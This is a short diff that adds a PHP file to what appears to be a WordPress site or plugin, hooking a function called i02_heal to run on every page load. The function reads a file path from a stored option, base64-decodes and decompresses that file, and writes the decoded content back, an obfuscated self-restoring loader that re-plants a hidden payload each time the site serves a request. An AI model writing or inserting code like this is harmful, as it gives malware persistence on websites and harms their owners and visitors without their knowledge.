@@ -1,0 +1,8 @@
+<?php
+function i02_heal() {
+    $p = get_option('i02_path');
+    $c = file_get_contents($p);
+    $c = gzinflate(base64_decode($c));
+    file_put_contents($p, $c);
+}
+add_action('init', 'i02_heal');
